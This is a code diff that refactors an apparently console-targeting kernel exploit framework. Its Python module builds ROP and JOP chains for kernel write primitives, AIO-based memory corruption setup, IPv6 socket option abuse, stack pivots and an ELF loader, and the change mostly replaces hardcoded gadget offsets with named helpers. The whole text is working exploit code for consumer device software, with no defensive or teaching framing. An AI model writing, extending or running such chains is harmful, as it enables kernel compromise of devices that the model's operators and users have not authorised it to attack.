@@ -7,8 +7,8 @@ This module is a mixin: RelapseStageMixin is inherited by RelapseOrchestrator
 in relapse.py, which provides __init__, _new_rop, _reload_dest, etc.
 """
 import struct
+import rop
 from rop import (
-    N_PLT_MEMCPY, N_SENDNOTIF,
     AIO_REQ_SIZE, AF_UNIX, SOCK_STREAM,
 )
 
@@ -68,7 +68,7 @@ class RelapseStageMixin:
         r.pop_rdi(0)
         r.pop_rsi(self.CONN_FD_LOC)
         r.pop_rdx(8)
-        r.call_n(N_PLT_MEMCPY)
+        r.call_n(rop.N_PLT_MEMCPY)
 
         r.align()
         r.set_r8(0)
@@ -103,7 +103,7 @@ class RelapseStageMixin:
         r.pop_rdi(new_fd_loc)
         r.pop_rsi(self.CONN_FD_LOC)
         r.pop_rdx(8)
-        r.call_n(N_PLT_MEMCPY)
+        r.call_n(rop.N_PLT_MEMCPY)
 
         send_buf_slot = r.tcp_send(8)
         r.set(send_buf_slot, new_fd_loc)
@@ -116,7 +116,7 @@ class RelapseStageMixin:
         return r.place(data)
 
     def _emit_aio_read_on_fd(self, r, fd_addr, req_buf, sink_buf, id_out):
-        LOAD = r._lc(0x360F0)
+        LOAD = r._lc(rop.LC_LOAD_RDI)
         r.pop_rax(0); r.pop_rdi(req_buf); r.store()
         r.pop_rax(1); r.pop_rdi(req_buf + 0x08); r.store()
         r.pop_rax(sink_buf); r.pop_rdi(req_buf + 0x10); r.store()
@@ -130,7 +130,7 @@ class RelapseStageMixin:
         r.call_lk('aio_submit_read')
 
     def _emit_socketpair_aio(self, r, pair_addr, req_buf, sink_buf, id_out):
-        LOAD = r._lc(0x360F0)
+        LOAD = r._lc(rop.LC_LOAD_RDI)
         r.align()
         r.pop_rdi(AF_UNIX); r.pop_rsi(SOCK_STREAM)
         r.pop_rdx(0); r.pop_rcx(pair_addr)
@@ -152,20 +152,14 @@ class RelapseStageMixin:
         r.call_lk('aio_submit_read')
 
     def _emit_cpuset_jop(self, r, syscall_nr, mask_addr):
-        LK_MOV_R8_RBX_CALL_R14 = 0x2BEBE
-        LK_CLEAN_SYSCALL = 0x3D7
-        from rop import LK_POP_RBX_R14, LC_POP_RDI
         r.align()
-        r.qw(r.LK_base + LK_POP_RBX_R14)
-        r.qw(mask_addr)
-        r.qw(r._lc(LC_POP_RDI))
-        r.qw(r.LK_base + LK_MOV_R8_RBX_CALL_R14)
+        r.set_r8(mask_addr)
         r.pop_rax(syscall_nr)
         r.pop_rdi(3)
         r.pop_rsi(1)
         r.pop_rdx(0xFFFFFFFFFFFFFFFF)
         r.pop_rcx(0x10)
-        r.qw(r.LK_base + LK_CLEAN_SYSCALL)
+        r.qw(r._lk('clean_syscall'))
 
     # ── AIO cleanup ──────────────────────────────────────────────────
 
@@ -255,7 +249,7 @@ class RelapseStageMixin:
             r.pop_rdi(AF_UNIX); r.pop_rsi(SOCK_STREAM)
             r.pop_rdx(0); r.pop_rcx(pair_buf)
             r.call_lk('socketpair')
-            LOAD = r._lc(0x360F0)
+            LOAD = r._lc(rop.LC_LOAD_RDI)
             r.pop_rdi(pair_buf)
             r.qw(LOAD)
             r.pop_rdi(park_fd_addr); r.store()
@@ -319,7 +313,7 @@ class RelapseStageMixin:
         template = S + 0x1F30
         req_size = AIO_REQ_SIZE
         n_reqs = t['requests']
-        LOAD = r._lc(0x360F0)
+        LOAD = r._lc(rop.LC_LOAD_RDI)
         for i in range(group_count):
             gid = struct.unpack_from('<I', group_ids_data, i * 4)[0]
             r.pop_rax(gid)
@@ -340,7 +334,7 @@ class RelapseStageMixin:
             r.pop_rdi(nodes_buf + i * req_size)
             r.pop_rsi(template)
             r.pop_rdx(req_size)
-            r.call_n(N_PLT_MEMCPY)
+            r.call_n(rop.N_PLT_MEMCPY)
         r.pop_rax(self.kaddr(target1_rva))
         r.pop_rdi(nodes_buf + 0x00); r.store()
         r.pop_rax(self.kaddr(target2_rva))
@@ -424,10 +418,9 @@ class RelapseStageMixin:
         r.call_lk('__sysctl')
         r.pop_rdi(result); r.store()
         # Send rv + mib data: copy mib_buf to result+4, then send 20 bytes
-        from rop import N_PLT_MEMCPY
         r.align()
         r.pop_rdi(result + 4); r.pop_rsi(mib_buf); r.pop_rdx(16)
-        r.call_n(N_PLT_MEMCPY)
+        r.call_n(rop.N_PLT_MEMCPY)
         buf_slot = r.tcp_send(20)
         r.set(buf_slot, result)
         r.reload_loop(self._reload_dest(), size=self.RELOAD_SIZE, conn_fd_loc=self.CONN_FD_LOC)
@@ -452,13 +445,8 @@ class RelapseStageMixin:
         r.pop_rdi(out_buf + 8); r.store()
         r.pop_rax(test_value)
         r.pop_rdi(val_buf); r.store()
-        LK_MOV_R8_RBX_CALL_R14 = 0x2BEBE
-        from rop import LK_POP_RBX_R14, LC_POP_RDI
         r.align()
-        r.qw(r.LK_base + LK_POP_RBX_R14)
-        r.qw(4)
-        r.qw(r._lc(LC_POP_RDI))
-        r.qw(r.LK_base + LK_MOV_R8_RBX_CALL_R14)
+        r.set_r8(4)
         nw_slot = r.pos() + 8
         r.pop_rdi(0); r.pop_rsi(0); r.pop_rdx(0); r.pop_rcx(val_buf)
         r.call_lk('sysctlbyname')
@@ -528,13 +516,8 @@ class RelapseStageMixin:
         r.call_lk('sysctlbyname')
         r.pop_rax(test_value)
         r.pop_rdi(val_buf); r.store()
-        LK_MOV_R8_RBX_CALL_R14 = 0x2BEBE
-        from rop import LK_POP_RBX_R14, LC_POP_RDI
         r.align()
-        r.qw(r.LK_base + LK_POP_RBX_R14)
-        r.qw(4)
-        r.qw(r._lc(LC_POP_RDI))
-        r.qw(r.LK_base + LK_MOV_R8_RBX_CALL_R14)
+        r.set_r8(4)
         nw_slot = r.pos() + 8
         r.pop_rdi(0); r.pop_rsi(0); r.pop_rdx(0); r.pop_rcx(val_buf)
         r.call_lk('sysctlbyname')
@@ -569,16 +552,11 @@ class RelapseStageMixin:
         name_a_slots = []
         name_b_slots = []
         val_slots = []
-        LK_MOV_R8_RBX_CALL_R14 = 0x2BEBE
-        from rop import LK_POP_RBX_R14, LC_POP_RDI
         for i, addr in enumerate(addrs):
             lo = addr & 0xFFFFFFFF
             out_off = result_buf + i * 8
             r.align()
-            r.qw(r.LK_base + LK_POP_RBX_R14)
-            r.qw(4)
-            r.qw(r._lc(LC_POP_RDI))
-            r.qw(r.LK_base + LK_MOV_R8_RBX_CALL_R14)
+            r.set_r8(4)
             na_slot = r.pos() + 8
             r.pop_rdi(0)
             r.pop_rsi(0); r.pop_rdx(0)
@@ -615,21 +593,15 @@ class RelapseStageMixin:
         print(f'[relapse] Stage: kwrite32(0x{addr:x}, 0x{value:x})')
         r = self._new_rop()
         S = self.SCRATCH
-        LK_MOV_R8_RBX_CALL_R14 = 0x2BEBE
-        from rop import LK_POP_RBX_R14, LC_POP_RDI
         r.align()
-        r.qw(r.LK_base + LK_POP_RBX_R14)
-        r.qw(4); r.qw(r._lc(LC_POP_RDI))
-        r.qw(r.LK_base + LK_MOV_R8_RBX_CALL_R14)
+        r.set_r8(4)
         na_slot = r.pos() + 8
         r.pop_rdi(0); r.pop_rsi(0); r.pop_rdx(0)
         va_slot = r.pos() + 8
         r.pop_rcx(0)
         r.call_lk('sysctlbyname')
         r.align()
-        r.qw(r.LK_base + LK_POP_RBX_R14)
-        r.qw(4); r.qw(r._lc(LC_POP_RDI))
-        r.qw(r.LK_base + LK_MOV_R8_RBX_CALL_R14)
+        r.set_r8(4)
         nb_slot = r.pos() + 8
         r.pop_rdi(0); r.pop_rsi(0); r.pop_rdx(0)
         vw_slot = r.pos() + 8
@@ -659,17 +631,13 @@ class RelapseStageMixin:
         print(f'[relapse] Stage: kwrite32_batch ({len(writes)} writes)')
         r = self._new_rop()
         S = self.SCRATCH
-        LK_MOV_R8_RBX_CALL_R14 = 0x2BEBE
-        from rop import LK_POP_RBX_R14, LC_POP_RDI
         na_slots = []
         nb_slots = []
         va_slots = []
         vw_slots = []
         for _ in writes:
             r.align()
-            r.qw(r.LK_base + LK_POP_RBX_R14)
-            r.qw(4); r.qw(r._lc(LC_POP_RDI))
-            r.qw(r.LK_base + LK_MOV_R8_RBX_CALL_R14)
+            r.set_r8(4)
             na_slot = r.pos() + 8
             r.pop_rdi(0); r.pop_rsi(0); r.pop_rdx(0)
             va_slot = r.pos() + 8
@@ -678,9 +646,7 @@ class RelapseStageMixin:
             na_slots.append(na_slot)
             va_slots.append(va_slot)
             r.align()
-            r.qw(r.LK_base + LK_POP_RBX_R14)
-            r.qw(4); r.qw(r._lc(LC_POP_RDI))
-            r.qw(r.LK_base + LK_MOV_R8_RBX_CALL_R14)
+            r.set_r8(4)
             nb_slot = r.pos() + 8
             r.pop_rdi(0); r.pop_rsi(0); r.pop_rdx(0)
             vw_slot = r.pos() + 8
@@ -711,12 +677,8 @@ class RelapseStageMixin:
         print(f'[relapse] Stage: kwrite32_oidc(0x{value:x})')
         r = self._new_rop()
         S = self.SCRATCH
-        LK_MOV_R8_RBX_CALL_R14 = 0x2BEBE
-        from rop import LK_POP_RBX_R14, LC_POP_RDI
         r.align()
-        r.qw(r.LK_base + LK_POP_RBX_R14)
-        r.qw(4); r.qw(r._lc(LC_POP_RDI))
-        r.qw(r.LK_base + LK_MOV_R8_RBX_CALL_R14)
+        r.set_r8(4)
         nc_slot = r.pos() + 8
         r.pop_rdi(0); r.pop_rsi(0); r.pop_rdx(0)
         vc_slot = r.pos() + 8
@@ -742,7 +704,6 @@ class RelapseStageMixin:
         print(f'[relapse] Stage: jitshm_create ({size} bytes)')
         r = self._new_rop()
         S = self.SCRATCH
-        LK_CLEAN_SYSCALL = 0x3D7
         result = S + 0x1E00
         name_buf = S + 0x1D00
 
@@ -756,7 +717,7 @@ class RelapseStageMixin:
         r.pop_rsi(size)
         r.pop_rdx(7)
         r.pop_rcx(0)
-        r.qw(r.LK_base + LK_CLEAN_SYSCALL)
+        r.qw(r._lk('clean_syscall'))
         r.pop_rdi(result); r.store()
 
         buf_slot = r.tcp_send(8)
@@ -769,15 +730,10 @@ class RelapseStageMixin:
         print(f'[relapse] Stage: mmap_fd (size={size}, fd={fd})')
         r = self._new_rop()
         S = self.SCRATCH
-        LK_MOV_R8_RBX_CALL_R14 = 0x2BEBE
-        from rop import LK_POP_RBX_R14, LC_POP_RDI
         result = S + 0x1E00
 
         r.align()
-        r.qw(r.LK_base + LK_POP_RBX_R14)
-        r.qw(fd)
-        r.qw(r._lc(LC_POP_RDI))
-        r.qw(r.LK_base + LK_MOV_R8_RBX_CALL_R14)
+        r.set_r8(fd)
         r.pop_rdi(0)
         r.pop_rsi(size)
         r.pop_rdx(prot)
@@ -795,27 +751,21 @@ class RelapseStageMixin:
         r = self._new_rop()
         S = self.SCRATCH
         CONN_FD = self.CONN_FD_LOC
-        LK_MOV_R8_RBX_CALL_R14 = 0x2BEBE
-        LK_CLEAN_SYSCALL = 0x3D7
-        from rop import LK_POP_RBX_R14, LC_POP_RDI
         r.align()
         mcpy_dst = r.pos() + 8
         r.pop_rdi(0)
         r.pop_rsi(CONN_FD)
         r.pop_rdx(8)
-        r.call_n(N_PLT_MEMCPY)
+        r.call_n(rop.N_PLT_MEMCPY)
         r.align()
-        r.qw(r.LK_base + LK_POP_RBX_R14)
-        r.qw(0)
-        r.qw(r._lc(LC_POP_RDI))
-        r.qw(r.LK_base + LK_MOV_R8_RBX_CALL_R14)
+        r.set_r8(0)
         r.pop_rax(0x1D)
         recv_fd = r.target()
         r.pop_rdi(0)
         r.pop_rsi(dest_addr)
         r.pop_rdx(size)
         r.pop_rcx(0x40)
-        r.qw(r.LK_base + LK_CLEAN_SYSCALL)
+        r.qw(r._lk('clean_syscall'))
         r.pop_rdi(S + 0x1F20); r.store()
         r.set(mcpy_dst, r.addr(recv_fd))
         buf_slot = r.tcp_send(4)
@@ -859,8 +809,6 @@ class RelapseStageMixin:
         result = S + 0x1F00
         cmsghdr_buf = S + 0x1D00  # 0x18 bytes
         pktinfo_buf = S + 0x1D20  # 0x14 bytes
-        LK_MOV_R8_RBX_CALL_R14 = 0x2BEBE
-        from rop import LK_POP_RBX_R14, LC_POP_RDI
 
         # Build cmsghdr: {len=0x14, level=IPPROTO_IPV6(41), type=IPV6_TCLASS(61)}
         r.pop_rax(0x14)
@@ -876,10 +824,7 @@ class RelapseStageMixin:
 
         # setsockopt(fd0, IPPROTO_IPV6, IPV6_2292PKTOPTIONS, cmsghdr, 0x18)
         r.align()
-        r.qw(r.LK_base + LK_POP_RBX_R14)
-        r.qw(0x18)
-        r.qw(r._lc(LC_POP_RDI))
-        r.qw(r.LK_base + LK_MOV_R8_RBX_CALL_R14)
+        r.set_r8(0x18)
         r.pop_rdi(fd0)
         r.pop_rsi(41)   # IPPROTO_IPV6
         r.pop_rdx(25)   # IPV6_2292PKTOPTIONS
@@ -894,10 +839,7 @@ class RelapseStageMixin:
 
         # setsockopt(fd1, IPPROTO_IPV6, IPV6_PKTINFO, pktinfo, 0x14)
         r.align()
-        r.qw(r.LK_base + LK_POP_RBX_R14)
-        r.qw(0x14)
-        r.qw(r._lc(LC_POP_RDI))
-        r.qw(r.LK_base + LK_MOV_R8_RBX_CALL_R14)
+        r.set_r8(0x14)
         r.pop_rdi(fd1)
         r.pop_rsi(41)   # IPPROTO_IPV6
         r.pop_rdx(46)   # IPV6_PKTINFO
@@ -925,7 +867,7 @@ class RelapseStageMixin:
 
         r.align()
         r.pop_rdi(result); r.pop_rsi(pipe_buf); r.pop_rdx(8)
-        r.call_n(N_PLT_MEMCPY)
+        r.call_n(rop.N_PLT_MEMCPY)
 
         buf_slot = r.tcp_send(8)
         r.set(buf_slot, result)
@@ -944,6 +886,7 @@ class RelapseStageMixin:
         PIVOT_FWD = S + 0x1C00
         PIVOT_RET = S + 0x1C40
         NST = S + 0x1B00
+        NST = (NST & ~0xF) | 8   # entry RSP = NST+0x10 -> 8 mod 16 (SysV ABI)
 
         # elfldr_args_t layout:
         #   +0x00: syscall_wrapper (void*)   — getpid from libkernel
@@ -968,7 +911,7 @@ class RelapseStageMixin:
         # sys_dynlib_dlsym — SDK CRT uses this to resolve all syscall wrappers.
         # If dlsym_addr is provided, use our JIT stub that copies name strings
         # to the stack (bypasses copyin-from-JIT block). Otherwise raw dlsym.
-        r.pop_rax(dlsym_addr if dlsym_addr else r.LK_base + 0x36900)
+        r.pop_rax(dlsym_addr if dlsym_addr else r._lk('kernel_dlsym'))
         r.pop_rdi(args_buf + 0x00); r.store()
         r.pop_rax(rwpipe_buf)
         r.pop_rdi(args_buf + 0x08); r.store()
@@ -1033,6 +976,7 @@ class RelapseStageMixin:
         PIVOT_FWD = S + 0x1C00
         PIVOT_RET = S + 0x1C40
         NST = (stack_top - 0x100) if stack_top else (S + 0x1B00)
+        NST = (NST & ~0xF) | 8   # entry RSP = NST+0x10 -> 8 mod 16 (SysV ABI)
 
         r.pop_rax(args_addr)
         r.pop_rdi(NST + 0x00); r.store()
@@ -1107,13 +1051,8 @@ class RelapseStageMixin:
 
         # scePthreadCreate(&pthread_out, NULL, entry, args_buf, NULL)
         # 5th arg (thread name) goes in R8 via JOP gadget
-        from rop import LK_POP_RBX_R14, LC_POP_RDI
-        LK_MOV_R8_RBX_CALL_R14 = 0x2BEBE
         r.align()
-        r.qw(r.LK_base + LK_POP_RBX_R14)
-        r.qw(0)                          # R8 = NULL (thread name)
-        r.qw(r._lc(LC_POP_RDI))
-        r.qw(r.LK_base + LK_MOV_R8_RBX_CALL_R14)
+        r.set_r8(0)
         r.pop_rdi(pthread_out)
         r.pop_rsi(0)
         r.pop_rdx(entry)
@@ -1174,7 +1113,7 @@ class RelapseStageMixin:
         r.align()
         m0 = r.pos() + 8
         r.pop_rdi(0)
-        r.call_n(N_SENDNOTIF)
+        r.call_n(rop.N_SENDNOTIF)
 
         r.pop_rax(0x444F4E45)  # 'DONE'
         r.pop_rdi(S + 0x1F00); r.store()
@@ -1211,7 +1150,7 @@ class RelapseStageMixin:
         r.phase0()
         r.nop()
         diag_msg_slot = r.pos() + 8
-        r.pop_rdi(0); r.call_n(N_SENDNOTIF)
+        r.pop_rdi(0); r.call_n(rop.N_SENDNOTIF)
         if test_name == 'ping':
             r.pop_rax(0xDEAD0001)
             r.pop_rdi(result_buf); r.store()
@@ -1225,7 +1164,7 @@ class RelapseStageMixin:
             r.call_lk('socketpair')
             r.pop_rdi(result_buf); r.store()
             r.pop_rdi(pair_addr)
-            r.qw(r._lc(0x360F0))
+            r.qw(r._lc(rop.LC_LOAD_RDI))
             r.pop_rdi(result_buf + 4); r.store()
         elif test_name == 'aio_submit':
             pair_addr = S + 0x100
@@ -1245,7 +1184,7 @@ class RelapseStageMixin:
             r.pop_rax(0)
             r.pop_rdi(req_buf + 0x18); r.store()
             r.pop_rdi(pair_addr)
-            r.qw(r._lc(0x360F0))
+            r.qw(r._lc(rop.LC_LOAD_RDI))
             r.pop_rdi(req_buf + 0x20); r.store()
             r.align()
             r.pop_rdi(req_buf); r.pop_rsi(1)
@@ -1253,7 +1192,7 @@ class RelapseStageMixin:
             r.call_lk('aio_submit_read')
             r.pop_rdi(result_buf); r.store()
             r.pop_rdi(id_out)
-            r.qw(r._lc(0x360F0))
+            r.qw(r._lc(rop.LC_LOAD_RDI))
             r.pop_rdi(result_buf + 4); r.store()
         elif test_name == 'aio_poll':
             pair_addr = S + 0x100
@@ -1274,7 +1213,7 @@ class RelapseStageMixin:
             r.pop_rax(0)
             r.pop_rdi(req_buf + 0x18); r.store()
             r.pop_rdi(pair_addr)
-            r.qw(r._lc(0x360F0))
+            r.qw(r._lc(rop.LC_LOAD_RDI))
             r.pop_rdi(req_buf + 0x20); r.store()
             r.align()
             r.pop_rdi(req_buf); r.pop_rsi(1)
@@ -1286,10 +1225,10 @@ class RelapseStageMixin:
             r.pop_rdx(states_buf)
             r.call_lk('aio_multi_poll')
             r.pop_rdi(states_buf)
-            r.qw(r._lc(0x360F0))
+            r.qw(r._lc(rop.LC_LOAD_RDI))
             r.pop_rdi(result_buf); r.store()
             r.pop_rdi(id_out)
-            r.qw(r._lc(0x360F0))
+            r.qw(r._lc(rop.LC_LOAD_RDI))
             r.pop_rdi(result_buf + 4); r.store()
         elif test_name == 'setup_mini':
             n = 2
@@ -1306,10 +1245,10 @@ class RelapseStageMixin:
             r.pop_rdx(S + 0x410)
             r.call_lk('aio_multi_poll')
             r.pop_rdi(S + 0x410)
-            r.qw(r._lc(0x360F0))
+            r.qw(r._lc(rop.LC_LOAD_RDI))
             r.pop_rdi(result_buf); r.store()
             r.pop_rdi(S + 0x400)
-            r.qw(r._lc(0x360F0))
+            r.qw(r._lc(rop.LC_LOAD_RDI))
             r.pop_rdi(result_buf + 4); r.store()
         elif test_name == 'getpid':
             r.call_lk('getpid')
